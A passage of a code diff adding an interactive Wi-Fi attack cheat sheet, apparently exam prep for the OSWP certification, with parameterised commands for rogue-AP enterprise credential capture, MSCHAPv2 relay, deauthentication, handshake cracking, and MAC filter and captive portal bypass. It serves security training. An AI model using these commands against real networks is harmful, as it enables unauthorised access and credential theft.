+    key_mgmt=WPA-EAP
+    eap=PEAP
+    identity="{identity}"
+    password="{pass}"
+    phase1="peaplabel=0"
+    phase2="auth=MSCHAPV2"
+}`},
+{title:"Connect",cmds:[
+{c:"sudo wpa_supplicant -i {iface} -c enterprise.conf"},
+]},
+{title:"Get IP", note:"new terminal",cmds:[
+{c:"sudo dhclient {iface} -v"},
+]},
+]},
+
+// ===================== WPA ENTERPRISE - HOSTAPD-MANA =====================
+{
+id:"ent-mana", cat:"ent", title:"WPA Enterprise (hostapd-mana manual)", desc:"Manual fake AP with hostapd-mana, FreeRADIUS certs.",
+steps:[
+{title:"Kill Processes",cmds:[
+{c:"sudo airmon-ng check kill"},
+]},
+{title:"Start Monitor Mode",cmds:[
+{c:"sudo airmon-ng start {iface}"},
+]},
+{title:"Scan & Capture",cmds:[
+{c:"sudo airodump-ng --band abg --manufacturer --wps {mon}"},
+{c:"sudo airodump-ng {mon} -w {cap} -c {channel} --wps"},
+]},
+{title:"Extract Identity from Capture", note:"need this for enterprise.conf later",cmds:[
+{c:"tshark -r {cap}-01.cap -Y '(eap && wlan.ra == {bssid}) && (eap.identity)' -T fields -e eap.identity"},
+{c:"# If no identity in capture, deauth a client first (step below), then check again"},
+{c:"# Note the identity username - you'll need it for the connection conf"},
+]},
+{title:"Extract Certificate from Capture",cmds:[
+{c:"tshark -r {cap}-01.cap -Y \"wlan.bssid == {bssid} && ssl.handshake.type == 11\" -V"},
+{c:"# Export .der in Wireshark: EAP > TLS > Certificate > Export Packet Bytes"},
+{c:"openssl x509 -inform der -in cert.der -text"},
+]},
+{title:"Prepare FreeRADIUS Certs", note:"match target's cert fields from openssl output above",cmds:[
+{c:"sudo apt install freeradius freeradius-utils",note:"if not installed"},
+{c:"# Edit ca.cnf - match these fields from target cert:"},
+{c:"sudo nano /etc/freeradius/3.0/certs/ca.cnf"},
+{c:"# [certificate_authority] section: countryName, stateOrProvinceName,"},
+{c:"# localityName, organizationName, emailAddress, commonName"},
+{c:"# Edit server.cnf - same fields:"},
+{c:"sudo nano /etc/freeradius/3.0/certs/server.cnf"},
+{c:"# [server] section: countryName, stateOrProvinceName,"},
+{c:"# localityName, organizationName, emailAddress, commonName"},
+{c:"# Also set: private_key_password = whatever"},
+{c:"# Regenerate certs:"},
+{c:"cd /etc/freeradius/3.0/certs/ && sudo rm -f dh && sudo make"},
+]},
+{title:"Create mana.eap_user", note:"save to /etc/hostapd-mana/mana.eap_user", conf:`* PEAP,TTLS,TLS,FAST
+"t" TTLS-PAP,TTLS-CHAP,TTLS-MSCHAP,MSCHAPV2,MD5,GTC,TTLS,TTLS-MSCHAPV2 "pass" [2]`},
+{title:"Write mana.conf", note:"hw_mode=g for 2.4GHz (ch 1-14), hw_mode=a for 5GHz (ch 36+)", conf:`ssid={essid}
+interface={iface2}
+driver=nl80211
+channel={channel}
+hw_mode=g
+ieee8021x=1
+eap_server=1
+eapol_key_index_workaround=0
+eap_user_file=/etc/hostapd-mana/mana.eap_user
+ca_cert=/etc/freeradius/3.0/certs/ca.pem
+server_cert=/etc/freeradius/3.0/certs/server.pem
+private_key=/etc/freeradius/3.0/certs/server.key
+private_key_passwd=whatever
+dh_file=/etc/freeradius/3.0/certs/dh
+auth_algs=1
+wpa=3
+wpa_key_mgmt=WPA-EAP
+wpa_pairwise=CCMP TKIP
+mana_wpe=1
+mana_credout=/tmp/hostapd.credout
+mana_eapsuccess=1
+mana_eaptls=1`},
+{title:"Stop Monitor on 2nd Interface", note:"hostapd needs managed mode",cmds:[
+{c:"sudo airmon-ng stop {mon}"},
+]},
+{title:"Run hostapd-mana",cmds:[
+{c:"sudo hostapd-mana mana.conf"},
+]},
+{title:"Deauth Clients", note:"new terminal, monitor on 1st interface",cmds:[
+{c:"sudo airmon-ng start {iface}"},
+{c:"sudo iwconfig {mon} channel {channel}"},
+{c:"sudo aireplay-ng -0 0 -a {bssid} -c {client} {mon}"},
+]},
+{title:"Crack (use asleap command from hostapd-mana output)",cmds:[
+{c:"asleap -C <challenge> -R <response> -W {wordlist}"},
+{c:"# Or use hashcat:"},
+{c:"hashcat -a 0 -m 5500 /tmp/hostapd.credout {wordlist} --force"},
+]},
+{title:"Stop Monitor",cmds:[
+{c:"sudo airmon-ng stop {mon}"},
+]},
+{title:"Write enterprise.conf", conf:`network={
+    ssid="{essid}"
+    scan_ssid=1
+    key_mgmt=WPA-EAP
+    eap=PEAP
+    identity="{identity}"
+    password="{pass}"
+    phase1="peaplabel=0"
+    phase2="auth=MSCHAPV2"
+}`},
+{title:"Connect",cmds:[
+{c:"sudo wpa_supplicant -i {iface} -c enterprise.conf"},
+]},
+{title:"Get IP", note:"new terminal",cmds:[
+{c:"sudo dhclient {iface} -v"},
+]},
+]},
+
+// ===================== ENTERPRISE RELAY =====================
+{
+id:"ent-relay", cat:"ent", title:"WPA Enterprise Relay (sycophant)", desc:"Relay MSCHAPv2 challenge/response to connect without cracking. Needs 3 interfaces.",
+steps:[
+{title:"Kill Processes",cmds:[
+{c:"sudo airmon-ng check kill"},
+]},
+{title:"Scan for Target (interface 3 / wlan2)",cmds:[
+{c:"sudo airmon-ng start wlan2"},
+{c:"sudo airodump-ng --band abg --manufacturer wlan2mon"},
+]},
+{title:"Set MAC on Sycophant Interface", note:"wlan1 MAC = target BSSID",cmds:[
+{c:"systemctl stop network-manager"},
+{c:"sudo airmon-ng stop wlan2mon"},
+{c:"ip link set {iface2} down"},
+{c:"macchanger -m {bssid} {iface2}"},
+{c:"ip link set {iface2} up"},
+]},
+{title:"Write sycophant.conf", note:"bssid_blacklist = MAC of your rogue AP interface (wlan0)", conf:`network={
+    ssid="{essid}"
+    scan_ssid=1
+    key_mgmt=WPA-EAP
+    identity=""
+    anonymous_identity=""
+    password=""
+    eap=PEAP
+    phase1="crypto_binding=0 peaplabel=0"
+    phase2="auth=MSCHAPV2"
+    bssid_blacklist=<wlan0_MAC>
+}`},
+{title:"Terminal 1: Run berate_ap (Rogue AP on wlan0)",cmds:[
+{c:"cd ~/tools/berate_ap/"},
+{c:"./berate_ap --eap --mana-wpe --wpa-sycophant --mana-credout outputMana.log {iface} lo \"{essid}\""},
+]},
+{title:"Terminal 2: Deauth Clients (wlan2)",cmds:[
+{c:"sudo airmon-ng start wlan2"},
+{c:"sudo iwconfig wlan2mon channel {channel}"},
+{c:"sudo aireplay-ng -0 0 wlan2mon -a {bssid} -c {client}"},
+]},
+{title:"Terminal 3: Run sycophant (wlan1)",cmds:[
+{c:"cd ~/tools/wpa_sycophant/"},
+{c:"./wpa_sycophant.sh -c sycophant.conf -i {iface2}"},
+]},
+{title:"Get IP (once sycophant connects)", note:"terminal 4",cmds:[
+{c:"sudo dhclient {iface2} -v"},
+]},
+]},
+
+// ===================== AP-LESS WPA HONEYPOT =====================
+{
+id:"apless-wpa", cat:"wpa", title:"AP-less WPA (Honeypot)", desc:"Client probing for a WPA network that doesn't exist. Create fake AP, capture handshake, crack.",
+steps:[
+{title:"Kill Processes",cmds:[
+{c:"sudo airmon-ng check kill"},
+]},
+{title:"Start Monitor & Find Probing Clients",cmds:[
+{c:"sudo airmon-ng start {iface}"},
+{c:"sudo airodump-ng --band abg --manufacturer --wps {mon}",note:"look for probes in bottom section"},
+]},
+{title:"Stop Monitor",cmds:[
+{c:"sudo airmon-ng stop {mon}"},
+]},
+{title:"Write rogue.conf", note:"use 2nd interface", conf:`interface={iface2}
+driver=nl80211
+hw_mode=g
+channel={channel}
+ssid={essid}
+mana_wpaout=hostapd.hccapx
+wpa=2
+wpa_key_mgmt=WPA-PSK
+wpa_pairwise=TKIP CCMP
+wpa_passphrase=12345678`},
+{title:"Run Fake AP", note:"CTRL+C when AP-STA-POSSIBLE-PSK-MISMATCH",cmds:[
+{c:"sudo hostapd-mana rogue.conf"},
+]},
+{title:"Crack",cmds:[
+{c:"hashcat -a 0 -m 2500 hostapd.hccapx {wordlist} --force"},
+{c:"# If 2500 fails:"},
+{c:"hcxhash3cap --hccapx=hostapd.hccapx -c aux.pcap"},
+{c:"hcxpcapngtool aux.pcap -o hash.22000"},
+{c:"hashcat -a 0 -m 22000 hash.22000 {wordlist} --force"},
+]},
+{title:"Write wpa.conf", conf:`network={
+    ssid="{essid}"
+    psk="{pass}"
+    scan_ssid=1
+    key_mgmt=WPA-PSK
+    proto=WPA2
+}`},
+{title:"Connect",cmds:[
+{c:"sudo wpa_supplicant -i {iface} -c wpa.conf"},
+]},
+{title:"Get IP", note:"new terminal",cmds:[
+{c:"sudo dhclient {iface} -v"},
+]},
+]},
+
+// ===================== ENTERPRISE TTLS-PAP =====================
+{
+id:"ent-ttls", cat:"ent", title:"WPA Enterprise TTLS Variants", desc:"Different EAP inner auth methods. Conf files for TTLS-PAP, TTLS-CHAP, TTLS-MSCHAPv2, PEAP-GTC.",
+steps:[
+{title:"Attack", note:"Use any Enterprise attack method above (eaphammer or hostapd-mana) to get credentials",cmds:[
+{c:"# Same attack flow as 'WPA Enterprise (eaphammer)' or 'hostapd-mana manual'"},
+]},
+{title:"PEAP-MSCHAPv2 conf", conf:`network={
+    ssid="{essid}"
+    scan_ssid=1
+    key_mgmt=WPA-EAP
+    eap=PEAP
+    identity="{identity}"
+    password="{pass}"
+    phase1="peaplabel=0"
+    phase2="auth=MSCHAPV2"
+}`},
+{title:"PEAP-GTC conf", conf:`network={
+    ssid="{essid}"
+    scan_ssid=1
+    key_mgmt=WPA-EAP
+    eap=PEAP
+    identity="{identity}"
+    password="{pass}"
+    phase1="peaplabel=0"
+    phase2="auth=GTC"
+}`},
+{title:"TTLS-PAP conf", note:"cleartext password", conf:`network={
+    ssid="{essid}"
+    scan_ssid=1
+    key_mgmt=WPA-EAP
+    eap=TTLS
+    identity="{identity}"
+    anonymous_identity="anon"
+    password="{pass}"
+    phase2="auth=PAP"
+}`},
+{title:"TTLS-CHAP conf", conf:`network={
+    ssid="{essid}"
+    scan_ssid=1
+    key_mgmt=WPA-EAP
+    eap=TTLS
+    identity="{identity}"
+    anonymous_identity="anon"
+    password="{pass}"
+    phase2="auth=CHAP"
+}`},
+{title:"TTLS-MSCHAPv2 conf", conf:`network={
+    ssid="{essid}"
+    scan_ssid=1
+    key_mgmt=WPA-EAP
+    eap=TTLS
+    identity="{identity}"
+    anonymous_identity="anon"
+    password="{pass}"
+    phase2="auth=MSCHAPV2"
+}`},
+{title:"EAP-TLS conf (certificate-based)", note:"requires client cert + key (no password cracking)", conf:`network={
+    ssid="{essid}"
+    scan_ssid=1
+    key_mgmt=WPA-EAP
+    eap=TLS
+    identity="{identity}"
+    ca_cert="/etc/cert/ca.pem"
+    client_cert="/etc/cert/user.pem"
+    private_key="/etc/cert/user.prv"
+    private_key_passwd="{pass}"
+}`},
+{title:"Connect (pick the right conf)",cmds:[
+{c:"sudo wpa_supplicant -i {iface} -c enterprise.conf"},
+]},
+{title:"Get IP", note:"new terminal",cmds:[
+{c:"sudo dhclient {iface} -v"},
+]},
+]},
+
+// ===================== HIDDEN SSID DISCOVERY =====================
+{
+id:"hidden-ssid", cat:"recon", title:"Hidden SSID Discovery", desc:"Reveal hidden network ESSID by deauthing clients to capture probe responses.",
+steps:[
+{title:"Kill Processes",cmds:[
+{c:"sudo airmon-ng check kill"},
+]},
+{title:"Start Monitor Mode",cmds:[
+{c:"sudo airmon-ng start {iface}"},
+]},
+{title:"Scan for Hidden Networks", note:"hidden SSID shows as <length: N> or blank in ESSID column",cmds:[
+{c:"sudo airodump-ng --band abg {mon}"},
+]},
+{title:"Focus on Hidden AP", note:"note associated client MACs",cmds:[
+{c:"sudo airodump-ng --bssid {bssid} -c {channel} {mon}"},
+]},
+{title:"Deauth Client to Reveal ESSID", note:"new terminal, probe response will contain SSID",cmds:[
+{c:"sudo aireplay-ng -0 5 -a {bssid} -c {client} {mon}",note:"targeted deauth"},
+{c:"sudo aireplay-ng -0 5 -a {bssid} {mon}",note:"broadcast deauth"},
+]},
+{title:"Brute Force ESSID (if no clients)", note:"when no clients to deauth",cmds:[
+{c:"mdk4 {mon} p -t {bssid} -f {wordlist}",note:"probe bruteforce with wordlist"},
+]},
+{title:"Read ESSID", note:"check airodump-ng output, hidden ESSID should now be visible",cmds:[
+{c:"# ESSID now visible in airodump-ng"},
+{c:"# Proceed with appropriate attack (WEP/WPA/Enterprise) using the revealed ESSID"},
+]},
+]},
+
+// ===================== MAC FILTER BYPASS =====================
+{
+id:"mac-bypass", cat:"recon", title:"MAC Filter Bypass", desc:"Bypass MAC address filtering by spoofing an allowed client MAC.",
+steps:[
+{title:"Kill Processes",cmds:[
+{c:"sudo airmon-ng check kill"},
+]},
+{title:"Monitor & Identify Allowed Clients",cmds:[
+{c:"sudo airmon-ng start {iface}"},
+{c:"sudo airodump-ng --bssid {bssid} -c {channel} {mon}",note:"note associated client MACs in STATION column"},
+]},
+{title:"Stop Monitor",cmds:[
+{c:"sudo airmon-ng stop {mon}"},
+]},
+{title:"Spoof MAC Address", note:"use a MAC from an associated client",cmds:[
+{c:"sudo ip link set {iface} down"},
+{c:"sudo macchanger -m {client} {iface}"},
+{c:"sudo ip link set {iface} up"},
+]},
+{title:"Verify Spoofed MAC",cmds:[
+{c:"macchanger --show {iface}"},
+]},
+{title:"Proceed with Attack",cmds:[
+{c:"# Interface now has a whitelisted MAC"},
+{c:"# Continue with WEP/WPA/Enterprise attack as appropriate"},
+{c:"# For monitor mode: sudo airmon-ng start {iface}"},
+]},
+]},
+
+// ===================== CAPTIVE PORTAL BYPASS =====================
+{
+id:"captive-portal", cat:"recon", title:"Captive Portal Bypass", desc:"Bypass captive portal by spoofing MAC of an already-authenticated client.",
+steps:[
+{title:"Connect to Open Network",cmds:[
+{c:"sudo ip link set {iface} up"},
+{c:"iwconfig {iface} essid \"{essid}\""},
+{c:"# Or use: nmcli dev wifi connect \"{essid}\""},
+]},
+{title:"Identify Authenticated Clients", note:"sniff traffic for active MACs",cmds:[
+{c:"sudo airodump-ng {mon} --essid \"{essid}\" -c {channel}",note:"look at STATION column"},
+{c:"# Or use Wireshark on the open network:"},
+{c:"# Filter: wlan.fc.type_subtype == 0x0028",note:"data frames from authenticated clients"},
+]},
+{title:"Spoof Authenticated Client MAC",cmds:[
+{c:"sudo ip link set {iface} down"},
+{c:"sudo macchanger -m {client} {iface}",note:"clone authenticated client's MAC"},
+{c:"sudo ip link set {iface} up"},
+]},
+{title:"Reconnect with Spoofed MAC",cmds:[
+{c:"iwconfig {iface} essid \"{essid}\""},
+{c:"sudo dhclient {iface} -v",note:"should bypass portal and get internet"},
+]},
+{title:"Verify Bypass",cmds:[
+{c:"ping -c 3 8.8.8.8",note:"if pings succeed, portal is bypassed"},
+{c:"curl -s http://example.com | head -5",note:"verify no redirect to portal"},
+]},
+]},
+
+// ===================== BETTERCAP WIRELESS =====================
+{
+id:"bettercap-wifi", cat:"recon", title:"Bettercap Wireless Recon & Attack", desc:"Alternative to aircrack-ng suite. Recon, deauth, handshake capture, and PMKID in one tool.",
+steps:[
+{title:"Start Bettercap",cmds:[
+{c:"sudo bettercap -iface {iface}",note:"interface auto-switches to monitor mode"},
+]},
+{title:"WiFi Recon",cmds:[
+{c:"wifi.recon on",note:"start discovering APs and clients"},
+{c:"wifi.show",note:"display discovered APs"},
+{c:"wifi.recon.channel {channel}",note:"lock to specific channel"},
+{c:'set ticker.commands "clear; wifi.show"',note:"auto-refresh display"},
+{c:"ticker on"},
+]},
+{title:"Deauth + Handshake Capture",cmds:[
+{c:"wifi.deauth {bssid}",note:"deauth all clients from target AP"},
+{c:"# Bettercap auto-captures handshakes to:"},
+{c:"# ~/bettercap-wifi-handshakes.pcap"},
+]},
+{title:"PMKID Clientless Attack",cmds:[
+{c:"wifi.assoc {bssid}",note:"send association to trigger PMKID"},
+{c:"wifi.assoc all",note:"try PMKID against all visible APs"},
+]},
+{title:"Convert & Crack",cmds:[
+{c:"hcxpcapngtool ~/bettercap-wifi-handshakes.pcap -o hash.22000"},
+{c:"hashcat -a 0 -m 22000 hash.22000 {wordlist} --force"},
+]},
+]},
+
+// ===================== KISMET ESSENTIALS (Module 14) =====================
+{
+id:"kismet-recon", cat:"recon", title:"Kismet Wireless Recon", desc:"Kismet passive wireless scanner for SSID discovery, signal mapping, and pcap logging (PEN-210 Module 14).",
+steps:[
+{title:"Install Kismet",cmds:[
+{c:"sudo apt install -y kismet",note:"Kali has it; otherwise see kismetwireless.net"},
+]},
+{title:"Start Kismet with Wireless Source",cmds:[
+{c:"sudo kismet -c {iface}",note:"auto-enables monitor mode; launches web UI"},
+{c:"# Kismet web UI: http://localhost:2501",note:"default credentials on first run - set a password"},
+{c:"# Kismet auto-puts the card into monitor mode (no manual airmon-ng needed)"},
+]},
+{title:"Kismet Console Commands",cmds:[
+{c:"sudo kismet -c {iface} --no-logging",note:"run without writing log files"},
+{c:"sudo kismet -c {iface}:{channel}",note:"lock to specific channel"},
+{c:"sudo kismet -c {iface} -c {iface2}",note:"multiple sources simultaneously"},
+]},
+{title:"Web UI Usage (localhost:2501)",cmds:[
+{c:"# Devices tab: lists all discovered APs and clients"},
+{c:"# Click an AP: see BSSID, channel, encryption, manufacturer, associated clients"},
+{c:"# SSIDs tab: lists all discovered SSIDs (including hidden networks by probe responses)"},
+{c:"# Packet Graphs: real-time packet rate and signal strength"},
+{c:"# Data Sources: manage capture interfaces"},
+]},
+{title:"Kismet Log Files",cmds:[
+{c:"ls -la ~/Kismet*.kismet",note:".kismet = main log (SQLite DB with all data)"},
+{c:"kismetdb_to_pcap --in Kismet-*.kismet --out capture.pcap",note:"convert kismet DB to pcap"},
+{c:"kismetdb_to_wiglecsv --in Kismet-*.kismet --out networks.csv",note:"export to CSV"},
+{c:"# Log location: current directory or ~/.kismet/ (configurable)"},
+]},
+]},
+
+// ===================== CHIPSET & DRIVER ID (Module 15) =====================
+{
+id:"chipset-drivers", cat:"ref", title:"Chipset & Driver Identification", desc:"Identify wireless adapter chipsets, drivers, and capabilities (PEN-210 Module 15).",
+steps:[
+{title:"Identify USB Wireless Adapters",cmds:[
+{c:"lsusb",note:"list all USB devices - find your wireless adapter vendor/product ID"},
+{c:"lsusb -v -d <vendor>:<product>",note:"verbose info for specific device"},
+]},
+{title:"Identify PCI/PCIe Wireless Adapters",cmds:[
+{c:"lspci",note:"list PCI devices"},
+{c:"lspci -vnn | grep -A 10 -i network",note:"detailed wireless card info"},
+]},
+{title:"Check Loaded Driver and Chipset",cmds:[
+{c:"airmon-ng",note:"shows interface, driver, and chipset in one view"},
+{c:"iw list",note:"full capability dump: supported bands, ciphers, interface modes"},
+{c:"iw phy",note:"list physical wireless devices and capabilities"},
+{c:"iw dev",note:"list active wireless interfaces with current state"},
+{c:"iwconfig",note:"legacy - shows mode, frequency, ESSID, signal"},
+]},
+{title:"Verify Monitor Mode & Injection Support",cmds:[
+{c:"iw list | grep -A 8 'Supported interface modes'",note:"look for 'monitor' in the list"},
+{c:"sudo aireplay-ng --test {mon}",note:"injection test (needs monitor mode active)"},
+{c:"sudo aireplay-ng -9 -e {essid} -a {bssid} {mon}",note:"injection test against specific AP"},
+]},
+{title:"Driver Information",cmds:[
+{c:"ethtool -i {iface}",note:"show driver name, version, firmware"},
+{c:"modinfo <driver_name>",note:"driver details - e.g. modinfo ath9k_htc"},
+{c:"dmesg | grep -i wireless",note:"kernel messages about wireless hardware"},
+{c:"dmesg | grep -i firmware",note:"check if firmware loaded correctly"},
+]},
+]},
+
+// ===================== EXAM INFO =====================
+{
+id:"exam-info", cat:"ref", title:"OSWP Exam Notes", desc:"Exam rules, proof retrieval, prohibited tools, and report format.",
+steps:[
+{title:"Exam Format",cmds:[
+{c:"# 3 wireless network scenarios (complete 2 of 3, one is mandatory)"},
+{c:"# Time: 3 hours 45 minutes exam + 24 hours for report"},
+{c:"# Open book: course materials and personal notes ALLOWED"},
+{c:"# AI chatbots / LLMs are PROHIBITED"},
+{c:"# OffSec provides: Kali Linux VM with wireless adapter"},
+{c:"# Only one scenario active at a time (switch via control panel)"},
+]},
+{title:"⚠ PROHIBITED Tools (instant fail)",cmds:[
+{c:"# DO NOT USE: wifite, wifiphisher, besside-ng"},
+{c:"# DO NOT USE: any automated wrapper, custom git code, or wizard"},
+{c:"# DO NOT USE: AI chatbots or LLMs"},
+{c:"# ALLOWED: aircrack-ng suite, airmon-ng, tmux, manual tools"},
+]},
+{title:"Proof Retrieval (REQUIRED after each scenario)",cmds:[
+{c:"# After connecting and getting IP, IMMEDIATELY get proof:"},
+{c:"curl http://192.168.1.1/proof.txt",note:"retrieve proof flag"},
+{c:"cat proof.txt",note:"display and copy the flag"},
+{c:"# Screenshot the proof.txt contents for your report"},
+{c:"# Also screenshot: ifconfig/ip showing IP, iwconfig showing connection"},
+]},
+{title:"Report Requirements",cmds:[
+{c:"# Filename: OSWP-OS-XXXXX-Exam-Report.pdf (your OS-ID)"},
+{c:"# Package as .7z archive, upload to upload.offsec.com"},
+{c:"# Include: step-by-step methodology, all commands used, screenshots"},
+{c:"# Document proof.txt contents and IP address for each completed scenario"},
+]},
+]},
+
+// ===================== QUICK REFERENCE =====================
+{
+id:"quick-ref", cat:"ref", title:"Quick Reference & Troubleshooting", desc:"Common commands, Wireshark filters, hashcat modes, troubleshooting tips.",
+steps:[
+{title:"Interface Management",cmds:[
+{c:"sudo airmon-ng check kill",note:"kill interfering processes"},
+{c:"sudo airmon-ng start {iface}",note:"start monitor mode"},
+{c:"sudo airmon-ng stop {mon}",note:"stop monitor mode"},
+{c:"sudo service NetworkManager start",note:"restart networking"},
+{c:"iwconfig",note:"show wireless interfaces & mode"},
+{c:"iw dev",note:"detailed wireless interface info"},
+{c:"rfkill list",note:"check if interfaces are blocked"},
+{c:"rfkill unblock wifi",note:"unblock Wi-Fi"},
+{c:"sudo ip link set {iface} up",note:"bring interface up"},
+{c:"sudo ip link set {iface} down",note:"bring interface down"},
+]},
+{title:"MAC Address Changing",cmds:[
+{c:"sudo ip link set {iface} down"},
+{c:"sudo macchanger -m {client} {iface}",note:"set specific MAC"},
+{c:"sudo macchanger -r {iface}",note:"random MAC"},
+{c:"sudo macchanger --show {iface}",note:"show current MAC"},
+{c:"sudo ip link set {iface} up"},
+]},
+{title:"Regulatory Domain (unlock channels/power)",cmds:[
+{c:"iw reg get",note:"show current reg domain"},
+{c:"sudo iw reg set US",note:"set to US (more channels)"},
+{c:"sudo iw reg set BO",note:"Bolivia (max TX power)"},
+{c:"iwlist {iface} channel",note:"list available channels"},
+]},
+{title:"Wireshark / tshark Display Filters",cmds:[
+{c:"wlan.fc.type == 0",note:"management frames only"},
+{c:"wlan.fc.type_subtype == 0x08",note:"beacons"},
+{c:"wlan.fc.type_subtype == 0x04",note:"probe requests"},
+{c:"wlan.fc.type_subtype == 0x05",note:"probe responses"},
+{c:"wlan.fc.type_subtype == 0x00",note:"association requests"},
+{c:"wlan.fc.type_subtype == 0x0b",note:"authentication frames"},
+{c:"wlan.fc.type_subtype == 0x0c",note:"deauthentication frames"},
+{c:"eapol",note:"WPA 4-way handshake frames"},
+{c:"eap",note:"EAP (enterprise) frames"},
+{c:"wlan.bssid == {bssid}",note:"filter by BSSID"},
+{c:"wlan.ssid == \"{essid}\"",note:"filter by ESSID"},
+{c:"wlan.fc.type == 0 && wlan.bssid == {bssid}",note:"mgmt frames for specific AP"},
+]},
+{title:"tshark One-Liners",cmds:[
+{c:"tshark -r {cap}-01.cap -Y 'eapol' -T fields -e wlan.sa -e wlan.da",note:"EAPOL endpoints"},
+{c:"tshark -r {cap}-01.cap -Y 'wlan.fc.type_subtype == 0x04' -T fields -e wlan.sa -e wlan.ssid",note:"list probe requests"},
+{c:"tshark -r {cap}-01.cap -Y 'wlan.fc.type_subtype == 0x08' -T fields -e wlan.bssid -e wlan.ssid -e wlan_radio.channel",note:"list APs from beacons"},
+{c:"tshark -r {cap}-01.cap -Y '(eap && wlan.ra == {bssid}) && (eap.identity)' -T fields -e eap.identity",note:"extract EAP identities"},
+]},
+{title:"Hashcat Mode Reference",cmds:[
+{c:"hashcat -m 2500  ... {wordlist} --force",note:"WPA/WPA2 hccapx (legacy)"},
+{c:"hashcat -m 22000 ... {wordlist} --force",note:"WPA/WPA2 pmkid/eapol (modern, preferred)"},
+{c:"hashcat -m 5500  ... {wordlist} --force",note:"NetNTLMv1 / MSCHAPv2 (enterprise)"},
+{c:"hashcat -m 5600  ... {wordlist} --force",note:"NetNTLMv2"},
+{c:"hashcat --show ...",note:"show cracked passwords from potfile"},
+{c:"# Rule-based attacks (apply common password mutations):"},
+{c:"hashcat -a 0 -m 22000 hash.22000 {wordlist} -r /usr/share/hashcat/rules/best64.rule",note:"best64: caps, suffixes, leetspeak"},
+{c:"hashcat -a 0 -m 22000 hash.22000 {wordlist} -r /usr/share/hashcat/rules/rockyou-30000.rule",note:"aggressive mutations"},
+{c:"hashcat -a 0 -m 22000 hash.22000 {wordlist} -r /usr/share/hashcat/rules/dive.rule",note:"large ruleset, slow but thorough"},
+]},
+{title:"Decrypt Captured Traffic (post-crack)",cmds:[
+{c:"airdecap-ng -w {pass} {cap}-01.cap",note:"decrypt WEP (hex key, no colons)"},
+{c:"airdecap-ng -p {pass} -e \"{essid}\" {cap}-01.cap",note:"decrypt WPA/WPA2"},
+{c:"# Output: capture-01-dec.cap (decrypted pcap)"},
+]},
+{title:"Quick Automation Tools (⚠ PROHIBITED ON EXAM)",cmds:[
+{c:"# ⚠ WARNING: besside-ng, wifite, wifiphisher, and any automated wrapper/wizard are PROHIBITED on the OSWP exam."},
+{c:"# These are for lab/practice ONLY. Using them on the exam = instant fail."},
+{c:"besside-ng -b {bssid} -c {channel} {mon}",note:"PROHIBITED ON EXAM — auto-capture WPA handshakes"},
+{c:"besside-ng {mon}",note:"PROHIBITED ON EXAM — auto-capture ALL nearby handshakes"},
+{c:"wifite --kill -i {mon}",note:"PROHIBITED ON EXAM — automated Wi-Fi attack suite"},
+]},
+{title:"Troubleshooting",cmds:[
+{c:"# Interface won't go to monitor mode:"},
+{c:"rfkill unblock wifi && sudo airmon-ng check kill && sudo airmon-ng start {iface}"},
+{c:"# Deauth not working (no handshake):"},
+{c:"sudo iwconfig {mon} channel {channel}",note:"ensure monitor is on correct channel"},
+{c:"# Try broadcast deauth instead of targeted:"},
+{c:"sudo aireplay-ng -0 10 -a {bssid} {mon}"},
+{c:"# Fake auth fails (WEP):"},
+{c:"macchanger --show {mon}",note:"verify MAC matches -h parameter"},
+{c:"# aircrack-ng says 0 handshakes:"},
+{c:"# Verify in Wireshark: filter 'eapol' - need msgs 1+2 (minimum) or all 4"},
+{c:"# dhclient hangs or fails:"},
+{c:"sudo ip addr flush dev {iface} && sudo dhclient {iface} -v"},
+{c:"# Channel hopping not working:"},
+{c:"sudo airmon-ng stop {mon} && sudo airmon-ng start {iface} {channel}",note:"pin channel on start"},
+{c:"# Multiple interfaces conflict:"},
+{c:"sudo airmon-ng check kill",note:"always kill NetworkManager first"},
+]},
+]},
+];
+
+// ---- RENDER ----
+const paramMap = {
+'{iface}':'p_iface','{mon}':'p_mon','{iface2}':'p_iface2',
+'{essid}':'p_essid','{bssid}':'p_bssid','{channel}':'p_channel',
+'{mac}':'p_mac','{client}':'p_client','{pass}':'p_pass',
+'{wordlist}':'p_wordlist','{cap}':'p_cap','{identity}':'p_identity'
+};
+const catLabels = {open:'Open',wep:'WEP',wpa:'WPA/WPA2',wpa3:'WPA3',wps:'WPS',ent:'Enterprise',recon:'Recon/Evasion',ref:'Reference'};
+
+function getParam(id){ return document.getElementById(id).value || document.getElementById(id).placeholder; }
+
+function substitute(text){
+  let result = '';
+  let i = 0;
+  while(i < text.length){
+    if(text[i]==='{'){
+      let end = text.indexOf('}',i);
+      if(end!==-1){
+        let token = text.substring(i,end+1);
+        if(paramMap[token]){
+          let val = getParam(paramMap[token]);
+          result += `<span class="param">${escHtml(val)}</span>`;
+          i = end+1;
+          continue;
+        }
+      }
+    }
+    result += escHtml(text[i]);
+    i++;
+  }
+  return result;
+}
+
+function getRawText(text){
+  let result = '';
+  let i = 0;
+  while(i < text.length){
+    if(text[i]==='{'){
+      let end = text.indexOf('}',i);
+      if(end!==-1){
+        let token = text.substring(i,end+1);
+        if(paramMap[token]){
+          result += getParam(paramMap[token]);
+          i = end+1;
+          continue;
+        }
+      }
+    }
+    result += text[i];
+    i++;
+  }
+  return result;
+}
+
+function escHtml(s){return s.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');}
+
+function renderNav(){
+  const nav = document.getElementById('nav');
+  nav.innerHTML = '';
+  scenarios.forEach((s,i)=>{
+    const btn = document.createElement('button');
+    btn.className = `nav-btn ${s.cat}`;
+    btn.textContent = s.title;
+    btn.onclick = ()=> showScenario(i);
+    nav.appendChild(btn);
+  });
+}
+
+function showScenario(idx){
+  document.querySelectorAll('.nav-btn').forEach((b,i)=> b.classList.toggle('active', i===idx));
+  document.querySelectorAll('.scenario').forEach(s=> s.classList.remove('active'));
+  const el = document.getElementById('sc-'+idx);
+  if(el) el.classList.add('active');
+}
+
+function renderAll(){
+  const container = document.getElementById('scenarios');
+  container.innerHTML = '';
+  scenarios.forEach((sc,si)=>{
+    const div = document.createElement('div');
+    div.className = 'scenario';
+    div.id = 'sc-'+si;
+    let html = `<div class="scenario-title">${escHtml(sc.title)}</div><div class="scenario-desc">${escHtml(sc.desc)}</div>`;
+    sc.steps.forEach((step,stepi)=>{
+      html += `<div class="step"><div class="step-header"><span class="step-num">${stepi+1}</span><span class="step-title">${escHtml(step.title)}</span>${step.note?`<span class="step-note">${escHtml(step.note)}</span>`:''}</div><div class="step-body">`;
+      if(step.cmds){
+        step.cmds.forEach(cmd=>{
